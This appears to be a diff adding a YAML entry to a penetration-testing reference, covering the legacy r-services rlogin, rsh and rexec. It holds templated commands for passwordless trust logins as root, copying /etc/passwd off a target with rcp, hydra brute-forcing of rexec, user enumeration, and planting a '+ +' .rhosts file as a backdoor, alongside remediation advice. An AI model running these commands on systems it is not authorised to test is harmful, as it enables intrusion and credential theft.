@@ -1,0 +1,151 @@
+id: r-services
+name: R-services (rlogin, rsh, rexec)
+button: R-svc
+ports:
+  - { port: 512, proto: tcp, default: true, note: rexec }
+  - { port: 513, proto: tcp, note: rlogin }
+  - { port: 514, proto: tcp, note: rsh / rcp }
+aliases: [rlogin, rsh, rexec, rcp, rwho, rusers, exec, login, shell]
+category: remote
+os: [unix, linux]
+tags: [anon, login, user-enum]
+summary: >
+  The unencrypted 1980s ancestors of SSH. A loose trust entry means you log in
+  without any password.
+
+about: |
+  The **r-services** (`rsh`, `rlogin`, `rexec`, `rcp`) give remote login and
+  remote commands between Unix hosts, **completely unencrypted**. They are rare
+  today but still turn up on old commercial Unix (Solaris, HP-UX, AIX) on
+  internal networks.
+
+  Besides passwords they accept **trust**: a host can be told "anyone coming
+  from host X as user Y may log in without a password". When that trust is
+  configured loosely (`+ +`), you simply log in. Testing takes a minute, so if
+  512–514 are open, test them.
+
+how_it_works: |
+  | Port | Daemon | Client | Does |
+  |---|---|---|---|
+  | **512/tcp** | `rexecd` | `rexec` | Run a command with username + password (cleartext), unless trust overrides it |
+  | **513/tcp** | `rlogind` | `rlogin` | Interactive login; trust files skip the password |
+  | **514/tcp** | `rshd` | `rsh` / `rcp` | Run a command / copy files; **trust only, no password at all** |
+  | 513/udp | `rwhod` | `rwho` | Broadcasts who is logged in where |
+
+  **Trust files** decide whether a passwordless login works:
+
+  | File | Scope |
+  |---|---|
+  | `/etc/hosts.equiv` | Global: trusted hosts and users for **all** accounts |
+  | `~/.rhosts` | Per user: who may log in **as this user** |
+
+  Each line names a host and a user, and `+` means "anything": `+ +` lets anyone
+  from anywhere in. Some setups also check your **local** username, so create a
+  local user with the trusted name and run the client as that user.
+
+auth_modes: [anon, creds]
+
+steps:
+  - id: scan
+    title: Scan it
+    why: Open ports are enough to try a login; nmap can't fingerprint these well.
+    tags: [scan]
+    tools:
+      - tool: nmap
+        commands:
+          - cmd: "sudo nmap -sV -p 512,513,514 {{target}}{{#outdir}} -oA {{outdir}}/rservices{{/outdir}}"
+    output: |
+      512/tcp open  exec?
+      513/tcp open  login?
+      514/tcp open  tcpwrapped        ← normal for rsh: it hangs up on nmap's probes
+    read_output:
+      - "`?` and `tcpwrapped` are expected here; go straight to the login step"
+
+  - id: trust-login
+    title: Log in through a trust entry
+    why: No password prompt and a shell or command output = trust lets you in.
+    details: |
+      Try every username you know: `root`, users from SMTP, SNMP or SMB. Install
+      the clients with `sudo apt install rsh-client` (package names vary). If the
+      trust line names a specific user, create that user locally
+      (`sudo useradd -m <name>`) and run the client as it.
+    tags: [anon, login]
+    tools:
+      - tool: rlogin
+        commands:
+          - cmd: "rlogin {{target}} -l {{#user}}{{user}}{{/user}}{{^user}}root{{/user}}"
+            note: "-l = the remote username to log in as"
+      - tool: rsh
+        commands:
+          - cmd: "rsh {{target}} -l {{#user}}{{user}}{{/user}}{{^user}}root{{/user}} id"
+            note: run one command
+          - cmd: "rcp {{#user}}{{user}}{{/user}}{{^user}}root{{/user}}@{{target}}:/etc/passwd ."
+            note: copy a file back
+    output: |
+      Last login: Tue Dec  2 21:34:10 from 10.10.14.4
+      [alice@legacy01 ~]$                     ← no password asked: trust entry
+    read_output:
+      - "A shell or `id` output without a password prompt = trust allows you"
+      - "`Permission denied` = no matching trust entry for that user"
+    next:
+      - text: "Writable home folder (via NFS, rsync, SMB)? Put a `.rhosts` with `+ +` in it, then rlogin as that user, and note it for cleanup"
+
+  - id: rexec
+    title: Log in with a password (rexec / rlogin)
+    why: rexec and rlogin also accept a password, sent in cleartext.
+    tags: [login]
+    when: [creds]
+    tools:
+      - tool: rlogin
+        commands:
+          - cmd: "rlogin {{target}} -l {{user}}"
+            note: asks for the password when no trust entry matches
+      - tool: hydra
+        commands:
+          - cmd: "hydra {{> hydra_creds}} rexec://{{target}}"
+
+  - id: rwho
+    title: See who is logged in
+    why: Every name goes into users.txt; root on a host shows where an admin works.
+    tags: [user-enum, anon]
+    tools:
+      - tool: rwho
+        commands:
+          - cmd: "rwho -a"
+            note: sessions announced on the local network (UDP 513 broadcasts)
+          - cmd: "rusers -al {{target}}"
+            note: one host in detail (needs rusersd on the target)
+    output: |
+      root          web01:pts/0      Dec  2 21:34
+      alice         workstn01:tty1   Dec  2 19:57
+    read_output:
+      - "Usernames → `users.txt`; `root` on `web01` = an admin is active there"
+
+config_review:
+  file: /etc/hosts.equiv
+  read: "cat /etc/hosts.equiv; find / -name .rhosts -ls 2>/dev/null"
+  rows:
+    - setting: "+ +"
+      why: Anyone from any host, as any user, without a password
+    - setting: "+ <host>"
+      why: Any user from that host
+    - setting: "<host> +"
+      why: That host, as any user (in .rhosts)
+    - setting: "~/.rhosts writable"
+      why: Anyone who can write it can add themselves
+
+report:
+  findings:
+    - R-services enabled (cleartext authentication and data)
+    - Permissive trust entries (`+`) in hosts.equiv or .rhosts
+  remediation: |
+    Disable rexec, rlogin and rsh and use SSH instead. Remove `hosts.equiv` and
+    `.rhosts` files.
+
+see_also: [ssh, nfs]
+sources:
+  - { title: "HackTricks: Pentesting rlogin / rsh", url: "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-rlogin.html" }
+
+seo:
+  title: "R-Services Enumeration (Ports 512-514): rlogin, rsh, rexec"
+  description: "R-services enumeration on ports 512, 513 and 514: rlogin, rsh and rexec, trust files (.rhosts, hosts.equiv), rwho and rusers, and why they are a finding."
